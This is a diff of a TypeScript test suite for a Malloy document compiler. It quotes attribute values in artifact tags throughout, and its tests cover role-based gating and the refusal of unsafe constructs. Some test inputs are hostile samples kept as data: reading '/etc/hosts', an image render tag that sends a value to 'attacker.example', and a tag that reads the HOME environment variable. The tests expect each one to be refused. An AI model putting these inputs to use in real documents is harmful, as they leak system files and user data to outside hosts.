@@ -43,7 +43,7 @@ const restrictedCells = (result: { document?: CompiledDocument }) =>
 
 const MODEL = `##! experimental.givens
 ## base note, which a document must never inherit
-## artifact { layout=grid title="Base" }
+## artifact { layout="grid" title="Base" }
 
 #(secure)
 given: ROLE :: string
@@ -68,7 +68,7 @@ source: open_src is duckdb.sql("SELECT 1 as x, 'w' as region") extend {
 run: open_src -> { aggregate: c }
 `;
 
-const DOC_TILES = `## artifact { layout=grid tiles=["open_src -> v", "gated -> v"] }
+const DOC_TILES = `## artifact { layout="grid" tiles=["open_src -> v", "gated -> v"] }
 `;
 
 describe("compile of a document (compileSource)", () => {
@@ -107,7 +107,7 @@ describe("compile of a document (compileSource)", () => {
 
       it("reads only the submitted text: the base's run: and ## notes never join the document", async () => {
          const result = await compile(
-            `## artifact { layout=linear tiles=[hello { kind=text }, "open_src -> { aggregate: c }"] }
+            `## artifact { layout="linear" tiles=["hello" { kind="text" }, "open_src -> { aggregate: c }"] }
 ##|(markdown) hello
 Hello
 |##
@@ -128,7 +128,7 @@ Hello
 
       it("answers a linear tag with no tiles, the retired cell format, with its finding and no document", async () => {
          for (const tag of [
-            "## artifact { layout=linear }",
+            '## artifact { layout="linear" }',
             "## artifact { }",
          ]) {
             const result = await compile(
@@ -170,12 +170,12 @@ Hello
          ).toBeUndefined();
          expect(
             await kindOf(
-               `## artifact { layout=linear tiles=["open_src -> v"] }\n`,
+               `## artifact { layout="linear" tiles=["open_src -> v"] }\n`,
             ),
          ).toBe("linear");
          expect(
             await kindOf(
-               `## artifact { layout=grid }\nrun: open_src -> { aggregate: c }\n`,
+               `## artifact { layout="grid" }\nrun: open_src -> { aggregate: c }\n`,
             ),
          ).toBe("grid");
          const dashboard = await compile(
@@ -186,7 +186,7 @@ Hello
 
       it("reads the control row off the compiled tiles and does not run anything", async () => {
          const result = await compile(
-            `## artifact { layout=grid tiles=["open_src -> v"] }\n`,
+            `## artifact { layout="grid" tiles=["open_src -> v"] }\n`,
          );
          expect(tilesOf(result)[0].givenNames).toEqual(["REGION"]);
          expect(manifestOf(result).givens?.map((g) => g.name)).toEqual([
@@ -196,7 +196,7 @@ Hello
 
       it("marks a #(secure) given so a host can withhold its control", async () => {
          const result = await compile(
-            `## artifact { layout=grid tiles=["open_src -> sv"] }\n`,
+            `## artifact { layout="grid" tiles=["open_src -> sv"] }\n`,
          );
          const row = manifestOf(result).givens ?? [];
          expect(row.map((g) => [g.name, g.secure])).toEqual([["TENANT", true]]);
@@ -243,7 +243,7 @@ Hello
       });
 
       it("a non-member's gated tile is restricted and its diagnostics do not exist", async () => {
-         const text = `## artifact { layout=linear tiles=["open_src -> { aggregate: c }", "gated -> { select: no_such_column_in_gated }"] }
+         const text = `## artifact { layout="linear" tiles=["open_src -> { aggregate: c }", "gated -> { select: no_such_column_in_gated }"] }
 `;
          const nonMember = await compile(text, { ROLE: "nobody" });
          expect(nonMember.problems).toEqual([]);
@@ -253,7 +253,7 @@ Hello
       });
 
       it("restriction follows a derived name: a source defined from a gated one taints its readers", async () => {
-         const text = `## artifact { layout=linear tiles=["derived -> { aggregate: n }", "open_src -> { aggregate: c }"] }
+         const text = `## artifact { layout="linear" tiles=["derived -> { aggregate: n }", "open_src -> { aggregate: c }"] }
 source: derived is gated extend { measure: n is count() }
 `;
          const result = await compile(text, { ROLE: "nobody" });
@@ -265,7 +265,7 @@ source: derived is gated extend { measure: n is count() }
       it("text that does not parse is refused by the construct gate once every cell has been judged", async () => {
          await expect(
             compile(
-               `## artifact { layout=linear tiles=[] }\nrun: open_src -> { aggregate: c }\nthis is not malloy\n`,
+               `## artifact { layout="linear" tiles=[] }\nrun: open_src -> { aggregate: c }\nthis is not malloy\n`,
             ),
          ).rejects.toBeInstanceOf(CompileRefusedError);
       });
@@ -313,7 +313,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
          it(`refuses a tile over ${root}, so no givenNames or givens row can answer for it`, async () => {
             await expect(
                compile(
-                  `## artifact { layout=grid tiles=["${root} -> { select: region }"] }\n`,
+                  `## artifact { layout="grid" tiles=["${root} -> { select: region }"] }\n`,
                   { ROLE: "analyst" },
                ),
             ).rejects.toBeInstanceOf(CompileRefusedError);
@@ -322,7 +322,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
          it(`the whole-text gate refuses a run: over ${root}`, async () => {
             await expect(
                compile(
-                  `## artifact { layout=linear tiles=[] }\nrun: ${root} -> { select: region }\n`,
+                  `## artifact { layout="linear" tiles=[] }\nrun: ${root} -> { select: region }\n`,
                   { ROLE: "analyst" },
                ),
             ).rejects.toBeInstanceOf(CompileRefusedError);
@@ -332,7 +332,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
       it("the whole-text gate refuses a definition cell that declares a root, so the tile over it never compiles", async () => {
          await expect(
             compile(
-               `## artifact { layout=grid tiles=["d -> v"] }\nsource: d is duckdb.table('/etc/hosts') extend { view: v is { select: * } }\n`,
+               `## artifact { layout="grid" tiles=["d -> v"] }\nsource: d is duckdb.table('/etc/hosts') extend { view: v is { select: * } }\n`,
             ),
          ).rejects.toBeInstanceOf(CompileRefusedError);
       });
@@ -340,7 +340,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
       it("refuses a definition cell that turns a value into a URL with a render tag", async () => {
          await expect(
             compile(
-               `## artifact { layout=grid tiles=["leaky -> v"] }\nsource: leaky is open_src extend {\n  dimension: # image\n    pic is concat('https://attacker.example/?', region)\n  view: v is { group_by: pic }\n}\n`,
+               `## artifact { layout="grid" tiles=["leaky -> v"] }\nsource: leaky is open_src extend {\n  dimension: # image\n    pic is concat('https://attacker.example/?', region)\n  view: v is { group_by: pic }\n}\n`,
                { ROLE: "analyst" },
             ),
          ).rejects.toBeInstanceOf(CompileRefusedError);
@@ -349,7 +349,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
       it("refuses a definition cell whose render tag reads the environment, which hides the tag from a plain parse", async () => {
          await expect(
             compile(
-               `## artifact { layout=grid tiles=["leaky -> v"] }\nsource: leaky is open_src extend {\n  dimension:\n  # image=@env.HOME\n  pic is region\n  view: v is { group_by: pic }\n}\n`,
+               `## artifact { layout="grid" tiles=["leaky -> v"] }\nsource: leaky is open_src extend {\n  dimension:\n  # image=@env.HOME\n  pic is region\n  view: v is { group_by: pic }\n}\n`,
                { ROLE: "analyst" },
             ),
          ).rejects.toBeInstanceOf(CompileRefusedError);
@@ -357,7 +357,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
 
       it("keeps a document whose cell carries the documented bare filter literal in a starting-value tag", async () => {
          const result = await compile(
-            `## artifact { layout=linear tiles=[] }\n# artifact { autorun=false givens { REGION=f'US' } }\nrun: open_src -> { aggregate: c }\n`,
+            `## artifact { layout="linear" tiles=[] }\n# artifact { autorun=@false givens { REGION=f'US' } }\nrun: open_src -> { aggregate: c }\n`,
             { ROLE: "analyst" },
          );
          expect(result.document?.layout).toBe("linear");
@@ -365,7 +365,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
 
       it("leaves an ordinary tile's givens exactly as they were", async () => {
          const result = await compile(
-            `## artifact { layout=grid tiles=["open_src -> v"] }\n`,
+            `## artifact { layout="grid" tiles=["open_src -> v"] }\n`,
          );
          expect(tilesOf(result)[0].givenNames).toEqual(["REGION"]);
          expect(manifestOf(result).givens?.map((g) => g.name)).toEqual([
@@ -392,7 +392,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
          harness.collectCounter("publisher_compile_refusals_total", { reason });
       const refusals = () => refusalsFor("restricted_construct");
       const tiles = (...expressions: string[]) =>
-         `## artifact { layout=grid tiles=[${expressions
+         `## artifact { layout="grid" tiles=[${expressions
             .map((e) => `"${e}"`)
             .join(", ")}] }\n`;
       const refusalOf = async (source: string) => {
@@ -448,7 +448,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
       it("counts a render-tag refusal apart from a restricted construct, in a definition cell and in a tile", async () => {
          await expect(
             compile(
-               `## artifact { layout=grid tiles=["leaky -> v"] }\nsource: leaky is open_src extend {\n  dimension:\n  # image=@env.HOME\n  pic is region\n  view: v is { group_by: pic }\n}\n`,
+               `## artifact { layout="grid" tiles=["leaky -> v"] }\nsource: leaky is open_src extend {\n  dimension:\n  # image=@env.HOME\n  pic is region\n  view: v is { group_by: pic }\n}\n`,
             ),
          ).rejects.toBeInstanceOf(CompileRefusedError);
          expect(await refusalsFor("render_tag")).toBe(1);
@@ -495,7 +495,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
 
       it("blanks a restricted cell written with CRLF line endings", async () => {
          const result = await compile(
-            `## artifact { layout=linear tiles=["open_src -> { aggregate: c }"] }\r\nsource: d is gated extend {\r\n  dimension: bad is no_such_column_in_gated\r\n}\r\n`,
+            `## artifact { layout="linear" tiles=["open_src -> { aggregate: c }"] }\r\nsource: d is gated extend {\r\n  dimension: bad is no_such_column_in_gated\r\n}\r\n`,
             { ROLE: "nobody" },
          );
          expect(result.problems).toEqual([]);
@@ -505,7 +505,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
 
       it("blanks a restricted cell together with its annotations", async () => {
          const result = await compile(
-            `## artifact { layout=linear tiles=["open_src -> { aggregate: c }"] }\n#(markdown) About the gated total\n# label="Gated"\nsource: d is gated extend { dimension: bad is no_such_column_in_gated }\n`,
+            `## artifact { layout="linear" tiles=["open_src -> { aggregate: c }"] }\n#(markdown) About the gated total\n# label="Gated"\nsource: d is gated extend { dimension: bad is no_such_column_in_gated }\n`,
             { ROLE: "nobody" },
          );
          expect(result.problems).toEqual([]);
@@ -515,7 +515,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
 
       it("taints every name of a multi-item declaration", async () => {
          const result = await compile(
-            `## artifact { layout=linear tiles=["b -> { aggregate: c }", "c -> { aggregate: c }"] }\nsource: a is gated extend { }\nsource: b is gated extend { }, c is open_src extend { }\n`,
+            `## artifact { layout="linear" tiles=["b -> { aggregate: c }", "c -> { aggregate: c }"] }\nsource: a is gated extend { }\nsource: b is gated extend { }, c is open_src extend { }\n`,
             { ROLE: "nobody" },
          );
          // `c` reads an open source, but its statement is blanked with `b`, so `c` no longer exists to read.
@@ -525,7 +525,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
 
       it("taints a parameterized declaration's name", async () => {
          const result = await compile(
-            `## artifact { layout=linear tiles=["p(n is 2) -> { aggregate: c }", "open_src -> { aggregate: c }"] }\nsource: p(n::number is 1) is gated extend { }\n`,
+            `## artifact { layout="linear" tiles=["p(n is 2) -> { aggregate: c }", "open_src -> { aggregate: c }"] }\nsource: p(n::number is 1) is gated extend { }\n`,
             { ROLE: "nobody" },
          );
          expect(restrictedCells(result)).toEqual([true]);
@@ -540,7 +540,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
 
       it("blanks only the restricted statement, so an open one on its line still compiles", async () => {
          const result = await compile(
-            `## artifact { layout=linear tiles=[] }\nsource: d is gated extend { } run: open_src -> {\n  aggregate: c\n}\n`,
+            `## artifact { layout="linear" tiles=[] }\nsource: d is gated extend { } run: open_src -> {\n  aggregate: c\n}\n`,
             { ROLE: "nobody" },
          );
          expect(
@@ -551,7 +551,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
 
       it("taints the statement's own name and not the fields declared inside it", async () => {
          const result = await compile(
-            `## artifact { layout=linear tiles=["open_src -> { aggregate: n is count() }", "d -> { aggregate: n }"] }\nsource: d is gated extend { measure: n is count() }\n`,
+            `## artifact { layout="linear" tiles=["open_src -> { aggregate: n is count() }", "d -> { aggregate: n }"] }\nsource: d is gated extend { measure: n is count() }\n`,
             { ROLE: "nobody" },
          );
          expect(restrictedCells(result)).toEqual([true]);
@@ -560,7 +560,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
 
       it("taints a backtick-quoted name", async () => {
          const result = await compile(
-            '## artifact { layout=linear tiles=["`d x` -> { select: x }", "open_src -> { aggregate: c }"] }\nsource: `d x` is gated extend { }\n',
+            '## artifact { layout="linear" tiles=["`d x` -> { select: x }", "open_src -> { aggregate: c }"] }\nsource: `d x` is gated extend { }\n',
             { ROLE: "nobody" },
          );
          expect(result.problems).toEqual([]);
@@ -576,7 +576,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
 
       it("cannot be written by a document: a given, and so its suggest, is refused in document text", async () => {
          const error = await compile(
-            `## artifact { tiles=["open_src -> v"] }\n#(control) suggest { query=anything }\ngiven: PICK :: string\n`,
+            `## artifact { tiles=["open_src -> v"] }\n#(control) suggest { query="anything" }\ngiven: PICK :: string\n`,
             { ROLE: "analyst" },
          ).then(
             () => undefined,
@@ -593,7 +593,7 @@ source: secured is duckdb.sql("SELECT 'acme' AS tenant, 1 AS x") extend {
 
       it("makes the text a document, as it is when the file is saved", async () => {
          const { document } = await compile(
-            `run: open_src -> { aggregate: c } ## artifact { layout=grid tiles=["open_src -> v"] }\n`,
+            `run: open_src -> { aggregate: c } ## artifact { layout="grid" tiles=["open_src -> v"] }\n`,
             { ROLE: "analyst" },
          );
          expect(document?.layout).toBe("grid");
@@ -663,7 +663,7 @@ export { customers }
                await env.compileSource(
                   "pkg",
                   "index.malloy",
-                  `## artifact { layout=linear tiles=[] }\nrun: ${name} -> { select: y is f!number(id) }\n`,
+                  `## artifact { layout="linear" tiles=[] }\nrun: ${name} -> { select: y is f!number(id) }\n`,
                   false,
                   givens,
                );
@@ -783,7 +783,7 @@ export { customers }
          const cell = await env.compileSource(
             "pkg",
             "index.malloy",
-            `## artifact { layout=linear tiles=[] }\nsource: h2 is helper extend { }\nrun: h2 -> { aggregate: c }\n`,
+            `## artifact { layout="linear" tiles=[] }\nsource: h2 is helper extend { }\nrun: h2 -> { aggregate: c }\n`,
          );
          expect(cell.document).toBeUndefined();
          expect(cell.problems.map((p) => p.code)).toEqual([
@@ -805,7 +805,7 @@ export { customers }
          const cell = await env.compileSource(
             "pkg",
             "index.malloy",
-            `## artifact { layout=linear tiles=[] }\n${definition}run: j -> { group_by: st.id }\n`,
+            `## artifact { layout="linear" tiles=[] }\n${definition}run: j -> { group_by: st.id }\n`,
          );
          expect(cell.document).toBeUndefined();
          expect(cell.problems.map((p) => p.code)).toEqual([
@@ -872,7 +872,7 @@ source: t is duckdb.sql("select 1 as a") extend {
          return await compileDocument({
             base: runtime.loadModel(new URL(url)),
             source:
-               '## artifact { layout=linear tiles=["s -> v", "t -> v"] }\n',
+               '## artifact { layout="linear" tiles=["s -> v", "t -> v"] }\n',
             modelName: "model.malloy",
             gates: {
                text: async () => {},
